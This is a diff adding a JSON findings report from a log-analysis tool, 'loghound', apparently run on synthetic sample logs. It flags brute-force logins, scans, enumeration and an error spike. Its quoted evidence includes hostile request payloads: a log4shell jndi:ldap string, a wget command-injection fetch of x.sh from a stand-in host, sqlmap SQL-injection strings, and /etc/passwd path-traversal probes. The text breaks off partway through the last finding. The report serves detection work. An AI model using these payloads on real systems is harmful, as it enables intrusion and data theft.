@@ -1,0 +1,1093 @@
+{
+  "tool": "loghound",
+  "version": "0.1.0",
+  "generated_at": "2026-12-22T19:40:29.406024+00:00",
+  "summary": {
+    "files": 3,
+    "events": 4129,
+    "findings": 24,
+    "by_severity": {
+      "critical": 4,
+      "high": 9,
+      "medium": 5,
+      "low": 6,
+      "info": 0
+    },
+    "start": "2026-12-21T08:00:00+00:00",
+    "end": "2026-12-21T20:00:00+00:00"
+  },
+  "files": [
+    {
+      "path": "samples/access.log",
+      "format": "access",
+      "lines": 3002,
+      "events": 3002,
+      "skipped": 0,
+      "malformed": 0
+    },
+    {
+      "path": "samples/app.jsonl",
+      "format": "json",
+      "lines": 869,
+      "events": 869,
+      "skipped": 0,
+      "malformed": 0
+    },
+    {
+      "path": "samples/auth.log",
+      "format": "ssh",
+      "lines": 400,
+      "events": 258,
+      "skipped": 142,
+      "malformed": 0
+    }
+  ],
+  "top_ips": [
+    {
+      "ip": "10.0.0.5",
+      "events": 144
+    },
+    {
+      "ip": "203.0.113.10",
+      "events": 120
+    },
+    {
+      "ip": "203.0.113.200",
+      "events": 120
+    },
+    {
+      "ip": "198.51.100.23",
+      "events": 90
+    },
+    {
+      "ip": "203.0.113.45",
+      "events": 65
+    },
+    {
+      "ip": "198.51.100.99",
+      "events": 40
+    },
+    {
+      "ip": "10.1.2.3",
+      "events": 30
+    },
+    {
+      "ip": "203.0.113.66",
+      "events": 24
+    },
+    {
+      "ip": "198.51.100.77",
+      "events": 19
+    },
+    {
+      "ip": "192.0.2.150",
+      "events": 8
+    }
+  ],
+  "findings": [
+    {
+      "rule": "success_after_bruteforce",
+      "severity": "critical",
+      "title": "Successful login from brute-forcing IP 203.0.113.45",
+      "description": "203.0.113.45 logged in successfully as admin after 64 failed attempts. Treat the account as possibly compromised.",
+      "ip": "203.0.113.45",
+      "count": 1,
+      "first_seen": "2026-12-21T11:15:20+00:00",
+      "last_seen": "2026-12-21T11:15:20+00:00",
+      "details": {
+        "users": [
+          "admin"
+        ],
+        "failed_attempts": 64
+      },
+      "evidence": [
+        {
+          "location": "samples/auth.log:135",
+          "line": "Dec 21 11:15:20 bastion sshd[5013]: Accepted password for admin from 203.0.113.45 port 51122 ssh2"
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "critical",
+      "title": "Possible log4shell attempt from 192.0.2.150",
+      "description": "2 requests matching the 'log4shell' pattern.",
+      "ip": "192.0.2.150",
+      "count": 2,
+      "first_seen": "2026-12-21T12:44:06+00:00",
+      "last_seen": "2026-12-21T12:44:08+00:00",
+      "details": {
+        "match": "log4shell",
+        "sample_paths": [
+          "/",
+          "/?x=%24%7Bjndi%3Aldap%3A%2F%2F192.0.2.150%2Fa%7D"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1152",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:06 +0000] \"GET / HTTP/1.1\" 404 193 \"-\" \"${jndi:ldap://192.0.2.150:1389/a}\""
+        },
+        {
+          "location": "samples/access.log:1153",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:08 +0000] \"GET /?x=%24%7Bjndi%3Aldap%3A%2F%2F192.0.2.150%2Fa%7D HTTP/1.1\" 404 223 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "critical",
+      "title": "Possible command injection attempt from 192.0.2.150",
+      "description": "1 request matching the 'command injection' pattern.",
+      "ip": "192.0.2.150",
+      "count": 1,
+      "first_seen": "2026-12-21T12:44:23+00:00",
+      "last_seen": "2026-12-21T12:44:23+00:00",
+      "details": {
+        "match": "command injection",
+        "sample_paths": [
+          "/cgi-bin/luci/;stok=/locale?form=country&cmd=;wget%20http://192.0.2.150/x.sh"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1159",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:23 +0000] \"GET /cgi-bin/luci/;stok=/locale?form=country&cmd=;wget%20http://192.0.2.150/x.sh HTTP/1.1\" 404 453 \"-\" \"Mozilla/5.0\""
+        }
+      ]
+    },
+    {
+      "rule": "success_after_bruteforce",
+      "severity": "critical",
+      "title": "Successful login from brute-forcing IP 198.51.100.77",
+      "description": "198.51.100.77 logged in successfully as carol after 18 failed attempts. Treat the account as possibly compromised.",
+      "ip": "198.51.100.77",
+      "count": 1,
+      "first_seen": "2026-12-21T15:11:31.026000+00:00",
+      "last_seen": "2026-12-21T15:11:31.026000+00:00",
+      "details": {
+        "users": [
+          "carol"
+        ],
+        "failed_attempts": 18
+      },
+      "evidence": [
+        {
+          "location": "samples/app.jsonl:534",
+          "line": "{\"timestamp\":\"2026-12-21T15:11:31.026Z\",\"level\":\"info\",\"service\":\"auth\",\"event\":\"login_success\",\"user\":\"carol\",\"client_ip\":\"198.51.100.77\"}"
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_user_agent",
+      "severity": "high",
+      "title": "Suspicious user agent (directory brute forcer) from 203.0.113.10",
+      "description": "120 requests with a user agent matching 'directory brute forcer': gobuster/3.6.",
+      "ip": "203.0.113.10",
+      "count": 120,
+      "first_seen": "2026-12-21T09:30:00+00:00",
+      "last_seen": "2026-12-21T09:30:22+00:00",
+      "details": {
+        "match": "directory brute forcer",
+        "user_agents": [
+          "gobuster/3.6"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:314",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /admin.bak HTTP/1.1\" 404 368 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:315",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /backup.bak HTTP/1.1\" 404 313 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:316",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /old.php HTTP/1.1\" 404 282 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:317",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /test.zip HTTP/1.1\" 404 283 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:318",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:01 +0000] \"GET /dev HTTP/1.1\" 404 174 \"-\" \"gobuster/3.6\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "high",
+      "title": "Possible sql injection attempt from 203.0.113.66",
+      "description": "24 requests matching the 'sql injection' pattern. Some were answered with 200: check whether they succeeded.",
+      "ip": "203.0.113.66",
+      "count": 24,
+      "first_seen": "2026-12-21T10:05:02+00:00",
+      "last_seen": "2026-12-21T10:05:56+00:00",
+      "details": {
+        "match": "sql injection",
+        "sample_paths": [
+          "/api/products?id=1%20AND%20SLEEP(5)",
+          "/api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL--",
+          "/api/products?id=1%27%20OR%20%271%27%3D%271",
+          "/api/products?id=1%27%29%20AND%20BENCHMARK(5000000%2CMD5(1))--"
+        ],
+        "statuses": [
+          200,
+          500
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:558",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:02 +0000] \"GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1\" 500 278 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:559",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:05 +0000] \"GET /api/products?id=1%20AND%20SLEEP(5) HTTP/1.1\" 200 39215 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:560",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:07 +0000] \"GET /api/products?id=1%27%20OR%20%271%27%3D%271 HTTP/1.1\" 200 3920 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:561",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:08 +0000] \"GET /api/products?id=1%27%29%20AND%20BENCHMARK(5000000%2CMD5(1))-- HTTP/1.1\" 200 14803 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:562",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:12 +0000] \"GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1\" 200 30122 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_user_agent",
+      "severity": "high",
+      "title": "Suspicious user agent (sqlmap) from 203.0.113.66",
+      "description": "24 requests with a user agent matching 'sqlmap': sqlmap/1.8.11#stable (https://sqlmap.org).",
+      "ip": "203.0.113.66",
+      "count": 24,
+      "first_seen": "2026-12-21T10:05:02+00:00",
+      "last_seen": "2026-12-21T10:05:56+00:00",
+      "details": {
+        "match": "sqlmap",
+        "user_agents": [
+          "sqlmap/1.8.11#stable (https://sqlmap.org)"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:558",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:02 +0000] \"GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1\" 500 278 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:559",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:05 +0000] \"GET /api/products?id=1%20AND%20SLEEP(5) HTTP/1.1\" 200 39215 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:560",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:07 +0000] \"GET /api/products?id=1%27%20OR%20%271%27%3D%271 HTTP/1.1\" 200 3920 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:561",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:08 +0000] \"GET /api/products?id=1%27%29%20AND%20BENCHMARK(5000000%2CMD5(1))-- HTTP/1.1\" 200 14803 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        },
+        {
+          "location": "samples/access.log:562",
+          "line": "203.0.113.66 - - [21/Dec/2026:10:05:12 +0000] \"GET /api/products?id=1%20UNION%20ALL%20SELECT%20NULL%2CNULL-- HTTP/1.1\" 200 30122 \"-\" \"sqlmap/1.8.11#stable (https://sqlmap.org)\""
+        }
+      ]
+    },
+    {
+      "rule": "brute_force",
+      "severity": "high",
+      "title": "Brute-force login attempts from 203.0.113.45",
+      "description": "64 failed logins, up to 64 within 300s (threshold 5). Targeted: admin, ubuntu, root.",
+      "ip": "203.0.113.45",
+      "count": 64,
+      "first_seen": "2026-12-21T11:12:02+00:00",
+      "last_seen": "2026-12-21T11:15:17+00:00",
+      "details": {
+        "peak_in_window": 64,
+        "window_seconds": 300,
+        "users": [
+          "admin",
+          "ubuntu",
+          "root"
+        ],
+        "sources": [
+          "ssh"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/auth.log:70",
+          "line": "Dec 21 11:12:02 bastion sshd[4747]: Failed password for admin from 203.0.113.45 port 38050 ssh2"
+        },
+        {
+          "location": "samples/auth.log:71",
+          "line": "Dec 21 11:12:06 bastion sshd[4749]: Failed password for admin from 203.0.113.45 port 58505 ssh2"
+        },
+        {
+          "location": "samples/auth.log:72",
+          "line": "Dec 21 11:12:09 bastion sshd[4750]: Failed password for admin from 203.0.113.45 port 58220 ssh2"
+        },
+        {
+          "location": "samples/auth.log:73",
+          "line": "Dec 21 11:12:13 bastion sshd[4755]: Failed password for root from 203.0.113.45 port 58737 ssh2"
+        },
+        {
+          "location": "samples/auth.log:74",
+          "line": "Dec 21 11:12:15 bastion sshd[4758]: Failed password for root from 203.0.113.45 port 44960 ssh2"
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "high",
+      "title": "Possible path traversal attempt from 192.0.2.150",
+      "description": "2 requests matching the 'path traversal' pattern.",
+      "ip": "192.0.2.150",
+      "count": 2,
+      "first_seen": "2026-12-21T12:44:15+00:00",
+      "last_seen": "2026-12-21T12:44:17+00:00",
+      "details": {
+        "match": "path traversal",
+        "sample_paths": [
+          "/download?file=../../../../etc/passwd",
+          "/static/..%2f..%2f..%2fetc/passwd"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1157",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:15 +0000] \"GET /static/..%2f..%2f..%2fetc/passwd HTTP/1.1\" 404 43 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        },
+        {
+          "location": "samples/access.log:1158",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:17 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 404 327 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        }
+      ]
+    },
+    {
+      "rule": "port_scan",
+      "severity": "high",
+      "title": "Port scan from 203.0.113.200",
+      "description": "120 distinct destination ports, up to 120 within 60s (threshold 15). Ports: 50, 209, 276, 284, 305, 524, 570, 878, 958, 1136, 1249, 1286 ….",
+      "ip": "203.0.113.200",
+      "count": 120,
+      "first_seen": "2026-12-21T13:30:00.063000+00:00",
+      "last_seen": "2026-12-21T13:30:13.486000+00:00",
+      "details": {
+        "distinct_ports": 120,
+        "peak_in_window": 120,
+        "ports": [
+          50,
+          209,
+          276,
+          284,
+          305,
+          524,
+          570,
+          878,
+          958,
+          1136,
+          1249,
+          1286,
+          1301,
+          1315,
+          1435,
+          1446,
+          1499,
+          1675,
+          1676,
+          1725,
+          1731,
+          1882,
+          1913,
+          2053,
+          2078,
+          2085,
+          2154,
+          2201,
+          2264,
+          2266,
+          2401,
+          2412,
+          2442,
+          2453,
+          2554,
+          2568,
+          2747,
+          2774,
+          2835,
+          2887,
+          3029,
+          3222,
+          3407,
+          3483,
+          3563,
+          3667,
+          3728,
+          3733,
+          3783,
+          3793,
+          3869,
+          3871,
+          3912,
+          3997,
+          4028,
+          4137,
+          4361,
+          4470,
+          4473,
+          4527,
+          5021,
+          5126,
+          5167,
+          5192,
+          5197,
+          5274,
+          5465,
+          5476,
+          5641,
+          5743,
+          5993,
+          6002,
+          6047,
+          6114,
+          6327,
+          6452,
+          6562,
+          6569,
+          6598,
+          6643,
+          6712,
+          6860,
+          7256,
+          7359,
+          7364,
+          7365,
+          7423,
+          7456,
+          7496,
+          7498,
+          7545,
+          7634,
+          7889,
+          7908,
+          7991,
+          8043,
+          8187,
+          8293,
+          8411,
+          8417
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/app.jsonl:312",
+          "line": "{\"ts\":1797859800063,\"event\":{\"action\":\"connection_blocked\"},\"source\":{\"ip\":\"203.0.113.200\"},\"destination\":{\"port\":2554},\"log\":{\"level\":\"notice\"}}"
+        },
+        {
+          "location": "samples/app.jsonl:313",
+          "line": "{\"ts\":1797859800155,\"event\":{\"action\":\"connection_blocked\"},\"source\":{\"ip\":\"203.0.113.200\"},\"destination\":{\"port\":2887},\"log\":{\"level\":\"notice\"}}"
+        },
+        {
+          "location": "samples/app.jsonl:314",
+          "line": "{\"ts\":1797859800247,\"event\":{\"action\":\"connection_blocked\"},\"source\":{\"ip\":\"203.0.113.200\"},\"destination\":{\"port\":3912},\"log\":{\"level\":\"notice\"}}"
+        },
+        {
+          "location": "samples/app.jsonl:315",
+          "line": "{\"ts\":1797859800368,\"event\":{\"action\":\"connection_blocked\"},\"source\":{\"ip\":\"203.0.113.200\"},\"destination\":{\"port\":8043},\"log\":{\"level\":\"notice\"}}"
+        },
+        {
+          "location": "samples/app.jsonl:316",
+          "line": "{\"ts\":1797859800470,\"event\":{\"action\":\"connection_blocked\"},\"source\":{\"ip\":\"203.0.113.200\"},\"destination\":{\"port\":7456},\"log\":{\"level\":\"notice\"}}"
+        }
+      ]
+    },
+    {
+      "rule": "brute_force",
+      "severity": "high",
+      "title": "Brute-force login attempts from 198.51.100.23",
+      "description": "45 failed logins, up to 32 within 300s (threshold 5). Targeted: deploy, oracle, ftp, ansible, support.",
+      "ip": "198.51.100.23",
+      "count": 45,
+      "first_seen": "2026-12-21T14:40:07+00:00",
+      "last_seen": "2026-12-21T14:47:26+00:00",
+      "details": {
+        "peak_in_window": 32,
+        "window_seconds": 300,
+        "users": [
+          "deploy",
+          "oracle",
+          "ftp",
+          "ansible",
+          "support",
+          "www-data",
+          "mysql",
+          "steam",
+          "pi",
+          "hadoop"
+        ],
+        "sources": [
+          "ssh"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/auth.log:203",
+          "line": "Dec 21 14:40:07 bastion sshd[5022]: Failed password for invalid user ansible from 198.51.100.23 port 31776 ssh2"
+        },
+        {
+          "location": "samples/auth.log:205",
+          "line": "Dec 21 14:40:12 bastion sshd[5027]: Failed password for invalid user support from 198.51.100.23 port 46411 ssh2"
+        },
+        {
+          "location": "samples/auth.log:207",
+          "line": "Dec 21 14:40:18 bastion sshd[5035]: Failed password for invalid user oracle from 198.51.100.23 port 42717 ssh2"
+        },
+        {
+          "location": "samples/auth.log:209",
+          "line": "Dec 21 14:40:27 bastion sshd[5047]: Failed password for invalid user www-data from 198.51.100.23 port 38487 ssh2"
+        },
+        {
+          "location": "samples/auth.log:211",
+          "line": "Dec 21 14:40:35 bastion sshd[5050]: Failed password for invalid user ftp from 198.51.100.23 port 45178 ssh2"
+        }
+      ]
+    },
+    {
+      "rule": "brute_force",
+      "severity": "high",
+      "title": "Brute-force login attempts from 198.51.100.77",
+      "description": "18 failed logins, up to 18 within 300s (threshold 5). Targeted: carol, erin, bob.",
+      "ip": "198.51.100.77",
+      "count": 18,
+      "first_seen": "2026-12-21T15:10:07.489000+00:00",
+      "last_seen": "2026-12-21T15:11:27.026000+00:00",
+      "details": {
+        "peak_in_window": 18,
+        "window_seconds": 300,
+        "users": [
+          "carol",
+          "erin",
+          "bob"
+        ],
+        "sources": [
+          "json"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/app.jsonl:513",
+          "line": "{\"timestamp\":\"2026-12-21T15:10:07.489Z\",\"level\":\"warning\",\"service\":\"auth\",\"event\":\"login_failed\",\"user\":\"bob\",\"client_ip\":\"198.51.100.77\",\"reason\":\"bad_password\"}"
+        },
+        {
+          "location": "samples/app.jsonl:514",
+          "line": "{\"timestamp\":\"2026-12-21T15:10:09.562Z\",\"level\":\"warning\",\"service\":\"auth\",\"event\":\"login_failed\",\"user\":\"carol\",\"client_ip\":\"198.51.100.77\",\"reason\":\"bad_password\"}"
+        },
+        {
+          "location": "samples/app.jsonl:515",
+          "line": "{\"timestamp\":\"2026-12-21T15:10:13.617Z\",\"level\":\"warning\",\"service\":\"auth\",\"event\":\"login_failed\",\"user\":\"carol\",\"client_ip\":\"198.51.100.77\",\"reason\":\"bad_password\"}"
+        },
+        {
+          "location": "samples/app.jsonl:517",
+          "line": "{\"timestamp\":\"2026-12-21T15:10:20.200Z\",\"level\":\"warning\",\"service\":\"auth\",\"event\":\"login_failed\",\"user\":\"erin\",\"client_ip\":\"198.51.100.77\",\"reason\":\"bad_password\"}"
+        },
+        {
+          "location": "samples/app.jsonl:518",
+          "line": "{\"timestamp\":\"2026-12-21T15:10:26.109Z\",\"level\":\"warning\",\"service\":\"auth\",\"event\":\"login_failed\",\"user\":\"bob\",\"client_ip\":\"198.51.100.77\",\"reason\":\"bad_password\"}"
+        }
+      ]
+    },
+    {
+      "rule": "brute_force",
+      "severity": "high",
+      "title": "Brute-force login attempts from 198.51.100.99",
+      "description": "40 failed logins, up to 40 within 300s (threshold 5). Targeted: unknown accounts.",
+      "ip": "198.51.100.99",
+      "count": 40,
+      "first_seen": "2026-12-21T16:02:02+00:00",
+      "last_seen": "2026-12-21T16:03:15+00:00",
+      "details": {
+        "peak_in_window": 40,
+        "window_seconds": 300,
+        "users": [],
+        "sources": [
+          "access"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1931",
+          "line": "198.51.100.99 - - [21/Dec/2026:16:02:02 +0000] \"POST /wp-login.php HTTP/1.1\" 401 506 \"-\" \"Mozilla/5.0 (compatible; WPBot/1.0)\""
+        },
+        {
+          "location": "samples/access.log:1932",
+          "line": "198.51.100.99 - - [21/Dec/2026:16:02:05 +0000] \"POST /wp-login.php HTTP/1.1\" 401 31 \"-\" \"Mozilla/5.0 (compatible; WPBot/1.0)\""
+        },
+        {
+          "location": "samples/access.log:1933",
+          "line": "198.51.100.99 - - [21/Dec/2026:16:02:06 +0000] \"POST /wp-login.php HTTP/1.1\" 401 391 \"-\" \"Mozilla/5.0 (compatible; WPBot/1.0)\""
+        },
+        {
+          "location": "samples/access.log:1934",
+          "line": "198.51.100.99 - - [21/Dec/2026:16:02:09 +0000] \"POST /wp-login.php HTTP/1.1\" 401 19 \"-\" \"Mozilla/5.0 (compatible; WPBot/1.0)\""
+        },
+        {
+          "location": "samples/access.log:1935",
+          "line": "198.51.100.99 - - [21/Dec/2026:16:02:10 +0000] \"POST /wp-login.php HTTP/1.1\" 401 346 \"-\" \"Mozilla/5.0 (compatible; WPBot/1.0)\""
+        }
+      ]
+    },
+    {
+      "rule": "path_scan",
+      "severity": "medium",
+      "title": "Web path scan from 203.0.113.10",
+      "description": "83 distinct paths answered with 404, up to 83 within 60s (threshold 20).",
+      "ip": "203.0.113.10",
+      "count": 120,
+      "first_seen": "2026-12-21T09:30:00+00:00",
+      "last_seen": "2026-12-21T09:30:22+00:00",
+      "details": {
+        "distinct_paths": 83,
+        "peak_in_window": 83,
+        "sample_paths": [
+          "/.git/HEAD",
+          "/.git/HEAD.bak",
+          "/.git/HEAD.php",
+          "/admin",
+          "/admin.bak",
+          "/admin.php",
+          "/api/v1",
+          "/api/v1.bak",
+          "/api/v1.php",
+          "/api/v1.zip",
+          "/api/v2.bak",
+          "/api/v2.php",
+          "/api/v2.zip",
+          "/backup",
+          "/backup.bak",
+          "/backup.php",
+          "/backup.zip",
+          "/cache",
+          "/cache.php",
+          "/cache.zip"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:314",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /admin.bak HTTP/1.1\" 404 368 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:315",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /backup.bak HTTP/1.1\" 404 313 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:316",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /old.php HTTP/1.1\" 404 282 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:317",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:00 +0000] \"GET /test.zip HTTP/1.1\" 404 283 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:318",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:01 +0000] \"GET /dev HTTP/1.1\" 404 174 \"-\" \"gobuster/3.6\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "medium",
+      "title": "Possible sensitive file probe attempt from 203.0.113.10",
+      "description": "4 requests matching the 'sensitive file probe' pattern.",
+      "ip": "203.0.113.10",
+      "count": 4,
+      "first_seen": "2026-12-21T09:30:03+00:00",
+      "last_seen": "2026-12-21T09:30:20+00:00",
+      "details": {
+        "match": "sensitive file probe",
+        "sample_paths": [
+          "/.git/HEAD",
+          "/.git/HEAD.bak",
+          "/.git/HEAD.php"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:333",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:03 +0000] \"GET /.git/HEAD HTTP/1.1\" 404 247 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:363",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:08 +0000] \"GET /.git/HEAD.bak HTTP/1.1\" 404 81 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:394",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:15 +0000] \"GET /.git/HEAD HTTP/1.1\" 404 431 \"-\" \"gobuster/3.6\""
+        },
+        {
+          "location": "samples/access.log:424",
+          "line": "203.0.113.10 - - [21/Dec/2026:09:30:20 +0000] \"GET /.git/HEAD.php HTTP/1.1\" 404 491 \"-\" \"gobuster/3.6\""
+        }
+      ]
+    },
+    {
+      "rule": "suspicious_request",
+      "severity": "medium",
+      "title": "Possible sensitive file probe attempt from 192.0.2.150",
+      "description": "4 requests matching the 'sensitive file probe' pattern.",
+      "ip": "192.0.2.150",
+      "count": 4,
+      "first_seen": "2026-12-21T12:44:10+00:00",
+      "last_seen": "2026-12-21T12:44:17+00:00",
+      "details": {
+        "match": "sensitive file probe",
+        "sample_paths": [
+          "/.env",
+          "/.git/config",
+          "/download?file=../../../../etc/passwd",
+          "/static/..%2f..%2f..%2fetc/passwd"
+        ],
+        "statuses": [
+          404
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:1155",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:10 +0000] \"GET /.env HTTP/1.1\" 404 538 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        },
+        {
+          "location": "samples/access.log:1156",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:13 +0000] \"GET /.git/config HTTP/1.1\" 404 414 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        },
+        {
+          "location": "samples/access.log:1157",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:15 +0000] \"GET /static/..%2f..%2f..%2fetc/passwd HTTP/1.1\" 404 43 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        },
+        {
+          "location": "samples/access.log:1158",
+          "line": "192.0.2.150 - - [21/Dec/2026:12:44:17 +0000] \"GET /download?file=../../../../etc/passwd HTTP/1.1\" 404 327 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\""
+        }
+      ]
+    },
+    {
+      "rule": "user_enumeration",
+      "severity": "medium",
+      "title": "Username enumeration from 198.51.100.23",
+      "description": "17 different non-existent user names tried, e.g. deploy, oracle, ftp, ansible, support, www-data.",
+      "ip": "198.51.100.23",
+      "count": 90,
+      "first_seen": "2026-12-21T14:40:06+00:00",
+      "last_seen": "2026-12-21T14:47:26+00:00",
+      "details": {
+        "distinct_users": 17,
+        "users": [
+          "deploy",
+          "oracle",
+          "ftp",
+          "ansible",
+          "support",
+          "www-data",
+          "mysql",
+          "steam",
+          "pi",
+          "hadoop",
+          "postgres",
+          "user",
+          "guest",
+          "jenkins",
+          "git"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/auth.log:202",
+          "line": "Dec 21 14:40:06 bastion sshd[5018]: Invalid user ansible from 198.51.100.23 port 31776"
+        },
+        {
+          "location": "samples/auth.log:203",
+          "line": "Dec 21 14:40:07 bastion sshd[5022]: Failed password for invalid user ansible from 198.51.100.23 port 31776 ssh2"
+        },
+        {
+          "location": "samples/auth.log:204",
+          "line": "Dec 21 14:40:11 bastion sshd[5023]: Invalid user support from 198.51.100.23 port 46411"
+        },
+        {
+          "location": "samples/auth.log:205",
+          "line": "Dec 21 14:40:12 bastion sshd[5027]: Failed password for invalid user support from 198.51.100.23 port 46411 ssh2"
+        },
+        {
+          "location": "samples/auth.log:206",
+          "line": "Dec 21 14:40:17 bastion sshd[5029]: Invalid user oracle from 198.51.100.23 port 42717"
+        }
+      ]
+    },
+    {
+      "rule": "error_spike",
+      "severity": "medium",
+      "title": "Error spike: 200 errors in 240s",
+      "description": "Up to 56 errors per 60s against a typical 0. Most common: 503 x128, 502 x37, 500 x35.",
+      "ip": null,
+      "count": 200,
+      "first_seen": "2026-12-21T18:15:00+00:00",
+      "last_seen": "2026-12-21T18:18:57+00:00",
+      "details": {
+        "bucket_seconds": 60,
+        "peak_per_bucket": 56,
+        "median_per_bucket": 0.0,
+        "error_kinds": {
+          "503": 128,
+          "502": 37,
+          "500": 35
+        },
+        "top_ips": [
+          "10.0.204.2",
+          "10.3.250.53",
+          "10.2.104.202",
+          "10.1.226.250",
+          "10.1.95.104"
+        ],
+        "top_paths": [
+          "/api/checkout"
+        ]
+      },
+      "evidence": [
+        {
+          "location": "samples/access.log:2474",
+          "line": "10.0.204.2 - - [21/Dec/2026:18:15:00 +0000] \"POST /api/checkout HTTP/1.1\" 502 110 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Mobile/15E148\""
+        },
+        {
+          "location": "samples/access.log:2475",
